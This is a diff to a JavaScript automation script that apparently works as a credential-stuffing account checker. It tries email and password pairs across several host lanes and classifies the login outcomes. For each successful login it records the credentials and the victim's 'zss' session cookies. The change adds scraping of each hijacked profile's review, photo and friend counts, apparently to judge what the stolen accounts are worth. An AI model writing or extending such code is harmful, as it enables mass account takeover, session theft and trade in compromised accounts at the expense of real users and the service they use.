@@ -516,17 +516,19 @@ const lanes = HOSTS.map((host, idx) => ({
       if (isSuccess) success++; else if (isClosed) closed++; else if (isInvalid) validated++;
       else if (isUnable) unable++; else if (isLink) link++; else unknown++;
 
-      let profileStatus = null, zss = null;
+      let profileStatus = null, zss = null, stats = null;
       if (isSuccess) {
         await sleep(2000);
-        profileStatus = await ev(lane, `(async()=>{ try { const r=await fetch('/profile',{credentials:'include'}); return r.status; } catch(e){ return -1; } })()`);
+        const pr = await ev(lane, `(async()=>{ try { const r=await fetch('/profile',{credentials:'include'}); const t=await r.text(); const num=(re)=>{const m=t.match(re);return m?+m[1]:0;}; const av=t.match(/"avatarUrl":"(https?:[^"]+)"/)||t.match(/class="photo-box-img"[^>]*src="([^"]+)"/); const a=t.match(/href="[^"]*(?:tab=reviews|#reviews)"[^>]*>\\s*<[^>]+>\\s*(\\d+)/i); const b=t.match(/href="[^"]*(?:tab=photos|#photos)"[^>]*>\\s*<[^>]+>\\s*(\\d+)/i); return JSON.stringify({s:r.status,reviews:num(/"reviewCount":(\\d+)/)||(a?+a[1]:0),photos:num(/"photoCount":(\\d+)/)||(b?+b[1]:0),friends:num(/"friendCount":(\\d+)/),avatar:!!av}); } catch(e){ return JSON.stringify({s:-1}); } })()`);
+        try { stats = JSON.parse(pr); } catch (e) { stats = { s: -1 }; }
+        profileStatus = stats.s;
         const ck = await sendS(lane, 'Network.getAllCookies', {});
         const all = (ck && ck.result && ck.result.cookies) || [];
         zss = all.filter(x => x.name === 'zss').map(x => ({ d: x.domain, len: (x.value || '').length }));
         successes.push({ email: c.email, pass: c.pass, lane: lane.host, profileStatus, zss });
       }
       const zssLen = zss && zss.length ? Math.max(...zss.map(x => x.len)) : 0;
-      rec({ i: i + 1, email: c.email, pass: c.pass, lane: lane.host, status: r.status, success: isSuccess, validated: isInvalid, unable: isUnable, link: isLink, closed: isClosed, tokLen: String(tok || '').length, tokMs, postMs, body: (r.body || '').slice(0, 110), profileStatus, zss: zss ? zss.length : 0, zssLen, ms: tokMs + postMs });
+      rec({ i: i + 1, email: c.email, pass: c.pass, lane: lane.host, status: r.status, success: isSuccess, validated: isInvalid, unable: isUnable, link: isLink, closed: isClosed, tokLen: String(tok || '').length, tokMs, postMs, body: (r.body || '').slice(0, 110), profileStatus, zss: zss ? zss.length : 0, zssLen, reviews: stats ? stats.reviews : null, photos: stats ? stats.photos : null, friends: stats ? stats.friends : null, avatar: stats ? stats.avatar : null, ms: tokMs + postMs });
       fin = true;
 
       if (isSuccess) {
